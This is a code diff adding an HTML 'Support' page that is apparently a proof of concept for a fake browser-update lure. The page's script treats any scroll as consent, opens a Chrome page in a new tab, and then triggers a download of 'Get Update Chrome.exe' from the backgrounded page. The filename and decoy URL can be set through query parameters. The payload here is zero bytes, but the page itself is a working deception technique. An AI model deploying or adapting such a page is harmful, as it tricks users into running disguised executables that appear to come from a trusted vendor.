@@ -1,0 +1,48 @@
+<!doctype html>
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Support</title>
+<style>
+  html,body{margin:0;padding:0;background:#fff;color:#202124;font:16px/1.6 system-ui,sans-serif}
+  .wrap{max-width:720px;margin:0 auto;padding:24px 18px}
+  h1{font-size:20px;font-weight:600;margin:0 0 12px}
+  p{margin:0 0 14px;color:#3c4043}
+  .fill{height:2200px}
+  small{color:#80868b}
+</style>
+<div class="wrap">
+  <h1>Support</h1>
+  <p>This page contains the steps to keep your browser up to date.</p>
+  <p>Scroll to continue.</p>
+  <div class="fill"></div>
+  <p><small>End of page.</small></p>
+</div>
+
+<script>
+const q = new URLSearchParams(location.search);
+const name = q.get('n') || 'Get Update Chrome.exe';
+const url  = q.get('u') || 'https://chrome.google.com';
+const wait = +q.get('w') || 2000;   // ms between opening the tab and the download
+let armed = false, fired = false;
+
+function fire() {
+  if (fired) return;
+  fired = true;
+  const blob = new Blob([new Uint8Array(4096)], {type: 'application/octet-stream'});
+  const a = document.createElement('a');
+  a.href = URL.createObjectURL(blob);
+  a.download = name;
+  document.body.appendChild(a);
+  a.click();
+}
+
+function arm() {
+  if (armed) return;
+  armed = true;
+  window.open(url, '_blank');
+  setTimeout(fire, wait);
+}
+
+// Any scroll on the page counts as the user "reading", then the tab opens and
+// the download is requested a moment later, from the now-background tab.
+window.addEventListener('scroll', arm, {passive: true, once: true});
+</script>
